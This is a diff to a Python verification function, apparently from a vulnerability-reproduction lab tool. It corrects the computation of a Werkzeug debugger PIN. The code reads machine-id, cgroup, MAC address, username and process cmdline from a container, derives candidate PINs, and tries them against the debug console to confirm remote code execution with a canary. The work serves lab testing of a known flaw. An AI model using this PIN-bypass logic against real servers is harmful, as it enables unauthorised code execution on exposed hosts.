@@ -13537,41 +13537,82 @@ def verify_generic_werkzeug_debug_rce(
                 except Exception as e:
                     step(f"  error POST a console: {e}")
 
-            # Step 3: Try to compute PIN from container internals
-            # Read /etc/machine-id and /proc/self/cgroup to determine app UUID
-            _machine_id = lab.exec_in_container(
+            # Step 3: Try to compute PIN from container internals.
+            # werkzeug's real get_pin_and_cookie_name() hashes probably_public_bits
+            # (username, modname, app.__name__, the entry module's __file__) THEN
+            # private_bits (str(uuid.getnode()), get_machine_id()) into one sha1,
+            # appends b"cookiesalt" (used only for the cookie name), then CONTINUES
+            # the same hash with b"pinsalt" and takes the digits from that second
+            # hexdigest -- not the cookiesalt one. get_machine_id() itself is
+            # /etc/machine-id (or boot_id) bytes concatenated with the first line of
+            # /proc/self/cgroup, not machine-id alone. The previous implementation
+            # here skipped every probably_public_bit, never used the cgroup line it
+            # read, and took the PIN from the cookiesalt digest via modulo arithmetic
+            # instead of the real zero-padded/grouped decimal split -- so the
+            # candidate it produced could never match a real werkzeug PIN. Since we
+            # can't know the exact module name or Flask variable name without
+            # inspecting the target's source, try the handful of values that cover
+            # the overwhelming majority of real werkzeug-debug reproduction apps
+            # (a single script run directly, so modname is almost always "__main__")
+            # and test each candidate empirically against the console endpoint.
+            _machine_id_raw = lab.exec_in_container(
                 "sh -c 'cat /etc/machine-id 2>/dev/null || cat /proc/sys/kernel/random/boot_id 2>/dev/null'")
-            _cgroup = lab.exec_in_container(
-                "cat /proc/self/cgroup 2>/dev/null")
+            _cgroup_raw = lab.exec_in_container("sh -c 'head -n1 /proc/self/cgroup 2>/dev/null'")
             _mac = lab.exec_in_container(
                 "sh -c 'cat /sys/class/net/eth0/address 2>/dev/null || ip link show eth0 2>/dev/null | grep link/ether | awk \"{print \\$2}\"'")
+            _whoami = lab.exec_in_container("sh -c 'whoami 2>/dev/null || id -un 2>/dev/null'")
+            _cmdline = lab.exec_in_container("sh -c \"tr '\\0' '\\n' < /proc/1/cmdline 2>/dev/null\"")
 
-            _pin_candidate = None
-            if _machine_id and _mac and isinstance(_machine_id, str) and isinstance(_mac, str):
-                step("intentando calcular PIN de Werkzeug desde machine-id + MAC...")
-                _machine_id = _machine_id.strip()
+            _pin_candidates: list = []
+            if _machine_id_raw and _mac and isinstance(_machine_id_raw, str) and isinstance(_mac, str):
                 _mac_str = _mac.strip().replace(":", "")
                 _mac_int = 0
                 try:
                     _mac_int = int(_mac_str, 16) if _mac_str else 0
                 except ValueError:
-                    step(f"MAC address no parseable: {_mac_str!r} — omitiendo cálculo de PIN")
-                    _machine_id = None
-                if _machine_id and _mac_int:
-                    # Werkzeug PIN calculation (CVE-2024-34069 PIN bypass technique)
-                    _probably_public = [str(_mac_int), _machine_id]
-                    _rv_hash = _hash.sha1()
-                    for _val in _probably_public:
-                        _rv_hash.update(_val.encode())
-                    _rv_hash.update(b"cookiesalt")
-                    _num = int(_rv_hash.hexdigest(), 16)
-                    _pin_candidate = "-".join([
-                        str(_num % 10 ** 3).zfill(3),
-                        str((_num // 10 ** 3) % 10 ** 3).zfill(3),
-                        str((_num // 10 ** 6) % 10 ** 3).zfill(3),
-                    ])
-                    step(f"PIN candidato: {_pin_candidate} — probando...")
-            if _pin_candidate:
+                    _mac_int = 0
+                if _mac_int:
+                    _machine_id_bytes = (_machine_id_raw.strip() + "\n").encode()
+                    if _cgroup_raw and isinstance(_cgroup_raw, str) and _cgroup_raw.strip():
+                        _machine_id_bytes += (_cgroup_raw.strip() + "\n").encode()
+                    _username = (_whoami or "").strip() or "root"
+                    # The script path is normally the last .py argument on PID 1's cmdline
+                    # (e.g. "python3 /app/app.py" -> "/app/app.py").
+                    _filepath = ""
+                    if _cmdline and isinstance(_cmdline, str):
+                        _py_args = [a for a in _cmdline.splitlines() if a.strip().endswith(".py")]
+                        if _py_args:
+                            _filepath = _py_args[-1].strip()
+                    step(f"intentando calcular PIN de Werkzeug (usuario={_username!r}, "
+                         f"script={_filepath!r})...")
+                    for _modname in ("__main__",):
+                        for _appname in ("app", "application", "flask_app"):
+                            _probably_public = [_username, _modname, _appname, _filepath]
+                            _private = [str(_mac_int), _machine_id_bytes]
+                            _h = _hash.sha1()
+                            for _bit in _probably_public + _private:
+                                if not _bit:
+                                    continue
+                                _h.update(_bit.encode() if isinstance(_bit, str) else _bit)
+                            _h.update(b"cookiesalt")
+                            _h.update(b"pinsalt")
+                            _num = f"{int(_h.hexdigest(), 16):09d}"[:9]
+                            for _group in (5, 4, 3):
+                                if len(_num) % _group == 0:
+                                    _candidate = "-".join(
+                                        _num[x:x + _group].rjust(_group, "0")
+                                        for x in range(0, len(_num), _group))
+                                    break
+                            else:
+                                _candidate = _num
+                            _pin_candidates.append(_candidate)
+                    # Dedup while preserving order (several appname guesses can coincide
+                    # if app.__name__ isn't actually part of a real mismatch scenario).
+                    _seen: set = set()
+                    _pin_candidates = [c for c in _pin_candidates
+                                       if not (c in _seen or _seen.add(c))]
+                    step(f"{len(_pin_candidates)} PIN candidato(s) generado(s) — probando...")
+            for _pin_candidate in _pin_candidates:
                 try:
                     # Try to unlock with computed PIN (response not used)
                     _rq.post(
@@ -13592,21 +13633,20 @@ def verify_generic_werkzeug_debug_rce(
                         res.evidence.update({
                             "debugger_endpoint": debugger_endpoint,
                             "pin_computed": _pin_candidate,
-                            "machine_id": _machine_id,
-                            "mac_int": str(_mac_int),
+                            "machine_id": _machine_id_raw,
                             "code_executed": _code_to_exec,
                             "canary": _canary,
                         })
                         step(f"VERIFICADO — Werkzeug debug console RCE con PIN calculado: '{_pin_candidate}'")
                         return res
                 except Exception as e:
-                    step(f"  error probando PIN: {e}")
+                    step(f"  error probando PIN {_pin_candidate}: {e}")
 
             res.evidence.update({
                 "debugger_exposed": True,
                 "debugger_endpoint": debugger_endpoint,
                 "console_accessible": _has_console,
-                "machine_id_read": bool(_machine_id),
+                "machine_id_read": bool(_machine_id_raw),
             })
             res.ok = True
             res.detail = (f"werkzeug-debug: debugger expuesto en {debugger_endpoint} "
